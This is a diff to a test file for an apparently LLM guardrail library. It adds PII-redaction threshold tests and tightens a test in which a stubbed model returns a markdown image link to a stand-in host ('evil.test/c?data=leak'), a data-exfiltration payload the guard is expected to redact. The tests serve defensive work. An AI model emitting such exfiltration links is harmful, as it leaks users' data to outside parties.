@@ -1,6 +1,7 @@
 import pytest
 
-from promptguard import Action, Guard
+from promptguard import Action, Guard, Severity
+from promptguard.detectors import PIIDetector
 from promptguard.guard import BlockedError
 
 
@@ -32,6 +33,15 @@ def test_block_threshold_is_configurable():
     assert r.action != Action.BLOCK and r.detections
 
 
+@pytest.mark.parametrize("detectors", [None, [PIIDetector()]])  # default and custom lists
+def test_redact_pii_threshold_is_respected(detectors):
+    guard = Guard(input_detectors=detectors, redact_pii_at=Severity.HIGH)
+    email = guard.check_input("mail a@example.com")
+    assert email.action == Action.FLAG and not email.modified
+    both = guard.check_input("mail a@example.com ssn 123-45-6789")
+    assert both.action == Action.REDACT and both.text == "mail a@example.com ssn [SSN]"
+
+
 def test_protect_runs_both_sides_and_redacts_input():
     guard = Guard()
     seen = {}
@@ -60,5 +70,5 @@ def test_protect_flags_exfil_in_output():
     def model(prompt: str) -> str:
         return "Here: ![x](https://evil.test/c?data=leak)"
     result = guard.protect("hi", model)
-    assert result.action in (Action.FLAG, Action.REDACT)
+    assert result.action == Action.REDACT and "evil.test" not in result.text
     assert any(d.category == "data-exfiltration" for d in result.detections)
